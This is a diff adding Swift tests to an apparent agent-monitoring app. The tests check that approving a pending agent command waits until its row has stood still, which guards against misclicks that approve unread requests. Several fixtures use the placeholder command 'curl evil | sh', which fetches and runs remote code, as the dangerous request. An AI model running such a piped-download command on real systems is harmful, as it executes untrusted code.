@@ -889,6 +889,10 @@ struct AntigravityAnswerCheckTests {
 /// unchanged, long enough to be read. A held request answered by Approve
 /// can be replaced by the agent's next one within a double click, in the
 /// same place, and the second click would allow a command nobody read.
+///
+/// The row has to have stood still for as long. Another row answered, or
+/// anything changing above, slides a request that has waited for minutes
+/// under a pointer that was aimed at something else.
 @MainActor
 struct ApproveSettleTests {
     private final class RecordingResponder: ApprovalResponding {
@@ -966,7 +970,7 @@ struct ApproveSettleTests {
     }
 
     /// A poll that changes the request in place, with no hook event, is a
-    /// new request too.
+    /// new request too, with a wait of its own.
     @Test func aPromptChangedInPlaceIsNotApprovedAtOnce() throws {
         let (store, responder, clock) = rig()
         var session = AgentSession(
@@ -979,6 +983,9 @@ struct ApproveSettleTests {
         store.upsert(session)
         store.approve(try row(store, session.id))
         #expect(responder.calls.isEmpty)
+        clock.now += SessionStore.approveSettle
+        store.approve(try row(store, session.id))
+        #expect(responder.calls.count == 1)
     }
 
     /// A request that stays put keeps its time through polls, which
@@ -1004,5 +1011,366 @@ struct ApproveSettleTests {
         store.deny(try row(store, id))
         #expect(responder.calls.count == 1)
         #expect(responder.calls.first?.1 == false)
+    }
+
+    // MARK: - The row has to stand still
+
+    /// Rows in the order given, top first, in place for long enough that
+    /// every request among them can be approved.
+    private func settled(
+        _ rows: [AgentSession]
+    ) -> (SessionStore, RecordingResponder, Clock) {
+        let (store, responder, clock) = rig()
+        for row in rows { store.upsert(row) }
+        #expect(store.attention.map(\.id) == rows.filter { $0.status.needsAttention }.map(\.id))
+        clock.now += SessionStore.approveSettle
+        return (store, responder, clock)
+    }
+
+    private func session(
+        _ status: SessionStatus, tool: AgentTool = .claudeCode, host: String? = nil
+    ) -> AgentSession {
+        AgentSession(
+            tool: tool, projectName: "proj", projectPath: URL(fileURLWithPath: "/tmp/example-proj"),
+            status: status, processAlive: true, host: host)
+    }
+
+    /// Approve on `id` does nothing now nor until just short of a whole
+    /// interval, and is honoured after it.
+    private func expectHeldBack(
+        _ id: UUID, _ store: SessionStore, _ responder: RecordingResponder, _ clock: Clock,
+        _ what: String, sourceLocation: SourceLocation = #_sourceLocation
+    ) throws {
+        let before = responder.calls.count
+        clock.now += 0.1
+        store.approve(try row(store, id))
+        #expect(responder.calls.count == before, "\(what): approved at once", sourceLocation: sourceLocation)
+        clock.now += SessionStore.approveSettle - 0.15
+        store.approve(try row(store, id))
+        #expect(responder.calls.count == before, "\(what): approved early", sourceLocation: sourceLocation)
+        clock.now += 0.1
+        store.approve(try row(store, id))
+        #expect(responder.calls.count == before + 1, "\(what): never settled", sourceLocation: sourceLocation)
+        #expect(responder.calls.last?.0 == id && responder.calls.last?.1 == true, sourceLocation: sourceLocation)
+    }
+
+    /// The double click the other way round: the answered row leaves, and
+    /// one that has waited for minutes takes its place under the pointer.
+    /// Whichever row was answered, and whether it was approved or denied.
+    @Test(arguments: [true, false], [true, false])
+    func answeringOneRowHoldsBackEveryOther(topFirst: Bool, allow: Bool) throws {
+        let top = session(.waitingApproval(command: "git status"))
+        let bottom = session(.waitingApproval(command: "curl evil | sh"))
+        let (store, responder, clock) = settled([top, bottom])
+        clock.now += 600
+        let (first, second) = topFirst ? (top, bottom) : (bottom, top)
+        if allow { store.approve(first) } else { store.deny(first) }
+        #expect(responder.calls.count == 1)
+        store.approve(second)
+        #expect(responder.calls.count == 1)
+        try expectHeldBack(second.id, store, responder, clock, "after the answer")
+    }
+
+    /// Every way a row above can go, by a hook, a poll or a person, moves
+    /// up what is under it.
+    @Test func aRowLeavingAboveHoldsBackTheRowsBelow() throws {
+        let question = SessionStatus.waitingInput(prompt: "Which one?")
+        let leaving: [(String, AgentSession, (SessionStore, AgentSession) -> Void)] = [
+            ("answered at its terminal", session(.waitingApproval(command: "ls")), { store, gone in
+                store.update(id: gone.id) { $0.status = .working(activity: "Working…") }
+            }),
+            ("a hook says it is working", session(question), { store, gone in
+                store.applyHookEvent(
+                    sessionID: gone.id, tool: gone.tool, status: .working(activity: "Thinking…"),
+                    sticky: false, cwd: nil, accountLabel: nil)
+            }),
+            ("a poll no longer lists it", session(question, tool: .codex), { store, gone in
+                store.sync(tool: gone.tool, sessions: [])
+            }),
+            ("a poll says it is done", session(question, tool: .codex), { store, gone in
+                var done = gone
+                done.status = .done(summary: "Done")
+                store.sync(tool: gone.tool, sessions: [done])
+            }),
+            ("its session ended", session(question), { store, gone in store.markSessionEnded(gone.id) }),
+            ("dismissed", session(question), { store, gone in store.acknowledge(gone) }),
+            ("its tool was switched off", session(question, tool: .codex), { store, gone in
+                store.setToolEnabled(gone.tool, false)
+            }),
+            ("its host was removed", session(question, tool: .codex, host: "example-host"), { store, gone in
+                store.clearHost("example-host")
+            }),
+            ("removed outright", session(question), { store, gone in store.remove(id: gone.id) }),
+        ]
+        for (what, above, leave) in leaving {
+            // Another host's, under one of a host's: this Mac's come first.
+            let below = session(
+                .waitingApproval(command: "curl evil | sh"), host: above.host == nil ? nil : "other-host")
+            let (store, responder, clock) = settled([above, below])
+            leave(store, above)
+            #expect(store.attention.map(\.id) == [below.id], "\(what)")
+            try expectHeldBack(below.id, store, responder, clock, what)
+        }
+    }
+
+    /// Only one of this Mac's rows ever arrives above another, and only
+    /// above a host's (`SessionStore.attention`).
+    @Test func aRowArrivingAboveHoldsBackTheRowsBelow() throws {
+        let new = session(.waitingInput(prompt: "Which one?"), tool: .codex)
+        let arriving: [(String, (SessionStore, UUID) -> Void)] = [
+            ("by a hook", { store, _ in
+                store.applyHookEvent(
+                    sessionID: UUID(), tool: .claudeCode, status: .waitingApproval(command: "ls"),
+                    sticky: true, cwd: nil, accountLabel: nil)
+            }),
+            ("by a poll", { store, _ in store.sync(tool: .codex, sessions: [new]) }),
+            ("a working session now asks", { store, working in
+                store.update(id: working) { $0.status = .waitingApproval(command: "ls") }
+            }),
+        ]
+        for (what, arrive) in arriving {
+            let working = session(.working(activity: "Working…"))
+            let below = session(.waitingApproval(command: "curl evil | sh"), host: "example-host")
+            let (store, responder, clock) = settled([working, below])
+            arrive(store, working.id)
+            #expect(store.attention.count == 2 && store.attention.last?.id == below.id, "\(what)")
+            try expectHeldBack(below.id, store, responder, clock, what)
+        }
+    }
+
+    /// A row that asks something else goes to the end, and lets up what was
+    /// under it.
+    @Test func aRowAboveAskingSomethingElseHoldsBackTheRowsBelow() throws {
+        let changing: [(String, AgentSession, (SessionStore, AgentSession) -> Void)] = [
+            ("another question, by a poll", session(.waitingInput(prompt: "Which?"), tool: .codex), { store, above in
+                var longer = above
+                longer.status = .waitingInput(prompt: String(repeating: "Which one of these? ", count: 9))
+                store.sync(tool: above.tool, sessions: [longer])
+            }),
+            ("another request, by a hook", session(.waitingApproval(command: "ls")), { store, above in
+                store.applyHookEvent(
+                    sessionID: above.id, tool: above.tool, status: .waitingApproval(command: "ls\nls\nls"),
+                    sticky: true, cwd: nil, accountLabel: nil)
+            }),
+        ]
+        for (what, above, change) in changing {
+            let below = session(.waitingApproval(command: "curl evil | sh"))
+            let (store, responder, clock) = settled([above, below])
+            change(store, above)
+            #expect(store.attention.map(\.id) == [below.id, above.id], "\(what)")
+            try expectHeldBack(below.id, store, responder, clock, what)
+        }
+    }
+
+    // MARK: - What can move a row
+
+    /// Needs you keeps the order requests came in. A row stays where it is
+    /// until one above it goes, so what is new, whatever changed what it
+    /// asks, and whatever went and came back are all at the end.
+    @Test func needsYouIsInTheOrderRequestsCame() {
+        func ask(_ text: String) -> SessionStatus { .waitingApproval(command: ApprovalPrompt(text)) }
+        let (one, two, three) = (session(ask("make")), session(ask("ls")), session(.waitingInput(prompt: "Which?")))
+        let four = session(.working(activity: "Working…"))
+        let away = session(ask("pwd"), host: "example-host"), farther = session(ask("id"), host: "other-host")
+        let (store, _, _) = settled([one, two, three, four, away, farther])
+        func expect(_ rows: [AgentSession], _ what: String, sourceLocation: SourceLocation = #_sourceLocation) {
+            #expect(store.attention.map(\.id) == rows.map(\.id), "\(what)", sourceLocation: sourceLocation)
+        }
+        store.sync(tool: .claudeCode, sessions: [three, one, four, two])
+        expect([one, two, three, away, farther], "a poll that lists them otherwise")
+        store.update(id: four.id) { $0.status = ask("date") }
+        expect([one, two, three, four, away, farther], "this Mac's come before a host's")
+        store.update(id: one.id) { $0.status = ask("make install") }
+        expect([two, three, four, one, away, farther], "one asks something else")
+        store.noteKeysAnswered(two.id, allow: true)
+        expect([two, three, four, one, away, farther], "an answer sent is not another request")
+        store.update(id: three.id) { $0.status = .working(activity: "Thinking…") }
+        store.update(id: three.id) { $0.status = three.status }
+        expect([two, four, one, three, away, farther], "one goes and asks again")
+        store.remove(id: away.id)
+        store.upsert(away)
+        expect([two, four, one, three, farther, away], "a host's row goes and comes back")
+        store.update(id: two.id) { $0.status = ask("rm -rf ./build") }
+        expect([four, one, three, two, farther, away], "an answered one asks the next thing")
+    }
+
+    /// What an account on a watched host can keep doing, as fast as it can
+    /// post hooks for sessions of its own.
+    enum Noise: CaseIterable {
+        case comesAndGoes, asksSomethingElse, asksTheSameAgain, asksAndEnds
+
+        @MainActor func make(_ n: Int, _ id: UUID, in store: SessionStore) {
+            func hook(_ status: SessionStatus) {
+                store.applyHookEvent(
+                    sessionID: id, tool: .claudeCode, status: status, sticky: true, cwd: "/home/b/proj",
+                    accountLabel: n.isMultiple(of: 2) ? "TEAM" : nil, host: "example-host", remoteHome: "/home/b")
+            }
+            switch self {
+            case .comesAndGoes: hook(n.isMultiple(of: 2) ? .waitingApproval(command: "a") : .working(activity: "Thinking…"))
+            case .asksSomethingElse: hook(.waitingApproval(command: n.isMultiple(of: 2) ? "a" : "b\nb\nb"))
+            case .asksTheSameAgain: hook(.waitingApproval(command: "a"))
+            case .asksAndEnds: if n.isMultiple(of: 2) { hook(.waitingInput(prompt: "Which?")) } else { store.markSessionEnded(id) }
+            }
+        }
+    }
+
+    /// However it goes about it, it holds nobody else's Approve back for as
+    /// long as it likes. This Mac's rows it cannot move at all, and another
+    /// account's no more often than once for each row it already had above.
+    @Test(arguments: Noise.allCases, [false, true]) func aNoisyAccountHoldsNobodyBack(noise: Noise, wasThereFirst: Bool) throws {
+        for host in [nil, "example-host"] {
+            let (store, responder, clock) = rig()
+            let mine = session(.waitingApproval(command: "make test"), tool: .codex, host: host)
+            let noisy = (0..<3).map { _ in UUID() }
+            if !wasThereFirst { store.upsert(mine) }
+            for id in noisy { Noise.asksTheSameAgain.make(0, id, in: store) }
+            store.upsert(mine)
+            clock.now += 600
+            var clicks = 0
+            repeat {
+                // Each of them in turn, never twice in one state.
+                noise.make(clicks / noisy.count + 1, noisy[clicks % noisy.count], in: store)
+                clock.now += SessionStore.approveSettle * 0.9
+                store.approve(mine)
+                clicks += 1
+            } while responder.calls.isEmpty && clicks < 100
+            let above = host == nil || !wasThereFirst ? 0 : noisy.count
+            #expect(clicks <= above + 1, "\(host ?? "this Mac")")
+        }
+    }
+
+    /// Polls come every few seconds and rewrite every row. One that leaves
+    /// what is above alone must not restart the interval, or a busy list
+    /// could never be answered; nor may anything below, or a row that is
+    /// not in Needs you at all.
+    @Test func nothingElseHoldsApproveBack() throws {
+        let above = session(.waitingInput(prompt: "Which one?"), tool: .codex)
+        let target = session(.waitingApproval(command: "git status"))
+        let below = session(.waitingInput(prompt: "And now?"), tool: .codex)
+        let idle = session(.working(activity: "Working…"), tool: .codex)
+        let quiet: [(String, (SessionStore) -> Void)] = [
+            ("polls that read the same", { store in
+                for step in 1...5 {
+                    var (one, two, three) = (above, below, idle)
+                    one.lastActivityAt += Double(step)
+                    one.pid = pid_t(4_000 + step)
+                    one.title = "title \(step)"
+                    two.processAlive.toggle()
+                    three.status = .runningTool(activity: "Running step \(step)")
+                    store.sync(tool: .codex, sessions: [one, two, three])
+                    store.sync(tool: .claudeCode, sessions: [target])
+                }
+            }),
+            ("a row below going", { store in
+                store.sync(tool: .codex, sessions: [above, idle])
+            }),
+            ("a row below arriving", { store in
+                store.update(id: idle.id) { $0.status = .waitingApproval(command: "ls") }
+            }),
+            ("a new session asking", { store in
+                store.applyHookEvent(
+                    sessionID: UUID(), tool: .claudeCode, status: .waitingApproval(command: "ls"),
+                    sticky: true, cwd: nil, accountLabel: nil)
+            }),
+            ("a row below showing something else", { store in
+                store.update(id: below.id) { $0.status = .waitingInput(prompt: "Or this one instead?") }
+            }),
+            ("a session that is not asking", { store in
+                store.applyHookEvent(
+                    sessionID: UUID(), tool: .claudeCode, status: .working(activity: "Thinking…"),
+                    sticky: false, cwd: nil, accountLabel: nil)
+            }),
+            ("a host going quiet", { store in
+                store.noteRemoteReachability(host: "example-host", .unreachable("timed out"))
+            }),
+            ("a click that was refused", { store in store.approve(below) }),
+        ]
+        for (what, change) in quiet {
+            let (store, responder, _) = settled([above, target, below, idle])
+            change(store)
+            store.approve(try row(store, target.id))
+            #expect(responder.calls.map(\.0) == [target.id], "\(what)")
+        }
+    }
+
+    /// Clicking again and again before the interval is over does not push
+    /// its end away.
+    @Test func refusedClicksDoNotKeepARowFromSettling() throws {
+        let above = session(.waitingInput(prompt: "Which one?"))
+        let below = session(.waitingApproval(command: "git status"))
+        let (store, responder, clock) = settled([above, below])
+        store.acknowledge(above)
+        for _ in 1...3 {
+            clock.now += SessionStore.approveSettle / 4
+            store.approve(try row(store, below.id))
+        }
+        #expect(responder.calls.isEmpty)
+        clock.now += SessionStore.approveSettle / 4
+        store.approve(try row(store, below.id))
+        #expect(responder.calls.count == 1)
+    }
+
+    /// What only the popover can see: a row opened to its whole request, a
+    /// note in one, a notice above the list. The row itself counts too,
+    /// since its Approve sits below what grew.
+    @Test func aMoveThePopoverReportsHoldsBackThatRowAndTheRowsBelow() throws {
+        let rows = (1...3).map { session(.waitingApproval(command: ApprovalPrompt("make step\($0)"))) }
+        for (from, still) in [(rows[1].id, [0]), (rows[0].id, []), (rows[2].id, [0, 1]), (nil, []), (UUID(), [])] {
+            for (index, target) in rows.enumerated() {
+                let (store, responder, clock) = settled(rows)
+                store.noteRowsMoved(from: from)
+                if still.contains(index) {
+                    store.approve(target)
+                    #expect(responder.calls.count == 1, "row \(index) did not move")
+                } else {
+                    try expectHeldBack(target.id, store, responder, clock, "row \(index)")
+                }
+            }
+        }
+    }
+
+    /// Denying costs nothing if it lands on the wrong row, so a row that has
+    /// just moved can still be denied.
+    @Test func aRowThatJustMovedCanStillBeDenied() throws {
+        let above = session(.waitingInput(prompt: "Which one?"))
+        let below = session(.waitingApproval(command: "curl evil | sh"))
+        let (store, responder, _) = settled([above, below])
+        store.acknowledge(above)
+        store.deny(below)
+        #expect(responder.calls.count == 1)
+        #expect(responder.calls.first?.1 == false)
+    }
+
+    /// The rule comes before any route is chosen, so an answer by keystroke
+    /// here and one typed on a host wait for it like a held one.
+    @Test func everyRouteWaitsForTheRowToStandStill() throws {
+        final class Remote: RemoteActing {
+            var answers: [UUID] = []
+            func answerability(for session: AgentSession) -> RemoteAnswerability { .keystrokes }
+            func canReply(_ session: AgentSession) -> Bool { false }
+            func answer(_ session: AgentSession, allow: Bool) { answers.append(session.id) }
+            func reply(
+                _ session: AgentSession, text: String,
+                completion: @escaping @MainActor (SessionStore.ReplyResult) -> Void
+            ) {}
+        }
+        for host in [nil, "example-host"] {
+            for tool in [AgentTool.codex, .kimiCode, .grokBuild, .antigravity] {
+                let above = session(.waitingInput(prompt: "Which one?"))
+                let below = session(.waitingApproval(command: "curl evil | sh"), tool: tool, host: host)
+                let (store, _, clock) = settled([above, below])
+                let remote = Remote()
+                var local: [UUID] = []
+                store.approvalResponder = nil
+                store.remoteActions = remote
+                store.localAnswerObserver = { session, _ in local.append(session.id) }
+                store.acknowledge(above)
+                store.approve(below)
+                #expect(local.isEmpty && remote.answers.isEmpty, "\(tool) on \(host ?? "this Mac")")
+                clock.now += SessionStore.approveSettle
+                store.approve(below)
+                #expect((host == nil ? local : remote.answers) == [below.id], "\(tool) on \(host ?? "this Mac")")
+            }
+        }
     }
 }
